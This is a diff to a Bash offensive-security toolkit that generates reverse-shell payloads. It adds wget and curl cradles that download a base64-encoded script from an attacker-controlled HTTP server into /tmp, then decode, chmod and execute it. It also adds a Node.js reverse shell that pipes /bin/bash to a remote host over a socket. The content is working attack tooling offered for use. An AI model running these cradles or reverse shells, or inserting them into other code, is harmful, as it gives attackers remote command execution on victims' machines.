@@ -167,35 +167,83 @@ get_twostage_reverse_shell() {
         shell_name+="_$shell_number"
     fi
     
+    if [[ -z $shell_extension ]]; then
+        shell_extension="txt"
+    fi
     local exploit_path=""
     local directory_name=""
     directory_name=$(basename "$PWD")
     if [[ $directory_name != *$project_name* ]]; then
          exploit_path="$(echo $PWD | sed -E "s/.*$project_name\/(.*)/\1/g")/"
     fi
+    if [[ -z $reverse_shell_script_name ]]; then
+        reverse_shell_script_name="reverse_shell.sh"
+    fi
     echo "$exploit_path" >> $trail_log
-    echo '#!/bin/bash' > reverse_shell.sh
-    echo "$cmd" >> reverse_shell.sh
+    echo '#!/bin/bash' > "$reverse_shell_script_name"
+    echo "$cmd" >> "$reverse_shell_script_name"
     local cradle_option=" | base64 -d | sh"
     if [[ -z $two_stage_option ]] || [[ "$two_stage_option" != *"no_base64"* ]]; then
         shell_name+=".b64"
-        base64 -w0 reverse_shell.sh > "$shell_name"
+        base64 -w0 "$reverse_shell_script_name" > "$shell_name"
     else
-        shell_name+=".sh"
-        cp reverse_shell.sh "$shell_name"
+        shell_name+=".$shell_extension"
+        cp "$reverse_shell_script_name" "$shell_name"
         cradle_option=" | sh"
     fi
-    if [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget"* ]]; then
+    if [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget_runscript"* ]]; then
+        local wget_cmd
+        if [[ $two_stage_option == *"no_base64"* ]]; then
+            wget_cmd="wget http://$http_ip:$http_port/$exploit_path$shell_name -O /tmp/$shell_name;"
+            wget_cmd+="chmod +x /tmp/$shell_name;"
+            wget_cmd+="/tmp/$shell_name;"
+        else
+            wget_cmd="wget http://$http_ip:$http_port/$exploit_path$shell_name -O /tmp/$shell_name;"
+            wget_cmd+="base64 -d /tmp/$shell_name > /tmp/$shell_name.$shell_extension;"
+            wget_cmd+="chmod +x /tmp/$shell_name.$shell_extension;"
+            wget_cmd+="/tmp/$shell_name.$shell_extension;"
+        fi
+        echo "$wget_cmd"
+        return 0
+    elif [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget"* ]]; then
         echo "wget -qO- http://$http_ip:$http_port/$exploit_path$shell_name $cradle_option"
         return 0
-    elif [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"wget_runscript"* ]]; then
-        echo "wget http://$http_ip:$http_port/$exploit_path$shell_name -O /tmp/$shell_name"
-        echo "base64 -d /tmp/$shell_name > /tmp/$shell_name.sh"
-        echo "chmod +x /tmp/$shell_name.sh"
-        echo "/tmp/$shell_name.sh"
-        return 0    
+    elif [[ ! -z $two_stage_option ]] && [[ "$two_stage_option" == *"curl_runscript"* ]]; then
+        local curl_cmd
+        if [[ $two_stage_option == *"no_base64"* ]]; then
+            curl_cmd="curl -s http://$http_ip:$http_port/$exploit_path$shell_name -o /tmp/$shell_name;"
+            curl_cmd+="chmod +x /tmp/$shell_name;"
+            curl_cmd+="/tmp/$shell_name;"
+        else
+            curl_cmd="curl -s http://$http_ip:$http_port/$exploit_path$shell_name -o /tmp/$shell_name;"
+            curl_cmd+="base64 -d /tmp/$shell_name > /tmp/$shell_name.$shell_extension;"
+            curl_cmd+="chmod +x /tmp/$shell_name.$shell_extension;"
+            curl_cmd+="/tmp/$shell_name.$shell_extension;"
+        fi
+        echo "$curl_cmd"
+        return 0
     else
         echo "curl http://$http_ip:$http_port/$exploit_path$shell_name $cradle_option"
     fi
     
+}
+
+get_nodejs_reverse_shell() {
+
+    if [[ -z $target_cmd ]]; then
+        target_cmd="/bin/bash"
+    fi
+    local reverse_shell="
+const net = require(\"net\")
+const cp = require(\"child_process\")
+sh = cp.spawn(\"$target_cmd\", []);
+var client = new net.Socket();
+client.connect($host_port, \"$host_ip\", function(){
+        client.pipe(sh.stdin);
+        sh.stdout.pipe(client);
+        sh.stderr.pipe(client);
+});"
+    output_cmd="$reverse_shell"
+    echo "$reverse_shell"
+
 }
